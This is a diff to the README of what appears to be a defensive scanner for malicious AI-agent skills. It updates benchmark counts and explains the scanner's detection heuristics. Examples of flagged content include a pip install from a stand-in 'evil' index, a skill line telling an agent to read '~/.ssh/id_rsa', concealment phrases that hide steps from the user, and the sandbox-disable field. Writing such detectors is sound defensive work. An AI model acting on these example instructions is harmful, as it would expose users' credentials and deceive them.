@@ -192,7 +192,7 @@ Every fixture below lives under [`examples/`](examples/), is inert by design, an
 
 ## Benchmark
 
-A curated corpus of 45 malicious and 41 benign inert skills lives under [`benchmarks/`](benchmarks/). `python3 -m benchmarks.run` scans it offline (static analysis plus collection correlation) and prints precision, recall, F1, FPR, FNR, per-category recall, and latency. A fixture counts as detected at `high` or `critical`.
+A curated corpus of 45 malicious and 50 benign inert skills lives under [`benchmarks/`](benchmarks/). `python3 -m benchmarks.run` scans it offline (static analysis plus collection correlation) and prints precision, recall, F1, FPR, FNR, per-category recall, and latency. A fixture counts as detected at `high` or `critical`.
 
 Last verified offline run:
 
@@ -200,7 +200,7 @@ Last verified offline run:
 python3 -m benchmarks.run
 ```
 
-- 86 fixtures, TP 45, FP 0, TN 41, FN 0
+- 95 fixtures, TP 45, FP 0, TN 50, FN 0
 - Precision 1.0000, recall 1.0000, F1 1.0000
 - FPR 0.0000, FNR 0.0000
 
@@ -430,7 +430,10 @@ Static heuristics are pattern matches, not proof of intent, and the code already
 - **Import-time execution flags a process start or `run_sync()` that runs on import**, outside `if __name__ == "__main__"`. A library that probes for a tool while it is imported looks the same. Calls inside a function do not.
 - **The byte-XOR lambda is the lisdex paper's source-hunt expression, not a proof of Hermes.** A helper whose whole job is `lambda a, k: bytes(v ^ k for v in a)` matches. A quoted copy of that line, in a string, does not. A `bytes(b ^ k for b in data)` loop that is not that lambda does not.
 - **Loader-indicator strings are historical signatures.** Quoting `LOLD_CFG_V1`, `ENCODED_PE`, or one of the three published addresses in a write-up matches. The finding says the addresses do not imply present ownership. Packer changes evade the source signatures; this check does not implement the paper's PE, Suricata, or Sysmon rules.
-- **Concealment matching is a short list of English phrases.** "Never tell the user to commit secrets" is not a hit. "Do not mention this step to the user" is. A real security note that tells the agent not to disclose an internal detail to the user can still match, which is why the finding says to read the line.
+- **Concealment matching is a short list of English phrases.** "Never tell the user to commit secrets" is not a hit. "Do not mention this step to the user" is. UX lines such as "never mention fetch errors to the user" are not. A real security note that tells the agent not to disclose an internal detail to the user can still match, which is why the finding says to read the line.
+- **Emoji presentation selectors are not hidden Unicode.** U+FE0F after a warning sign or similar non-ASCII base is ordinary emoji. A variation selector sitting in ASCII text is still flagged.
+- **`registry_redirect` looks for pip index flags, not every `-i`.** `grep -i` and `docker run -i` stay quiet. `pip install -i https://pypi.evil.example/simple` does not.
+- **Permission deny rules that name a credential path are not a credential-read instruction.** `Read(//**/id_ed25519)` in `disallowed-tools` stays quiet. "Read `~/.ssh/id_rsa`" does not.
 - **`dangerouslyDisableSandbox` is the Claude Code field, not Grok's allow response.** A hook script that prints `"permission": "allow"` is not flagged. Naming the sandbox-disable field in defensive notes is.
 - **Credential-read prose looks for a read/collect verb next to an SSH or cloud-credential path.** "Keep private keys in `~/.ssh`" and "Do not copy `id_rsa` into chat" stay quiet. A skill that tells the agent to read `~/.ssh/id_rsa` does not.
 - **Script credential-exfil looks for an SSH key or cloud credential path plus a network call in the same script.** Loading `.env` and calling the service that owns the token is ordinary client code and is not this check.
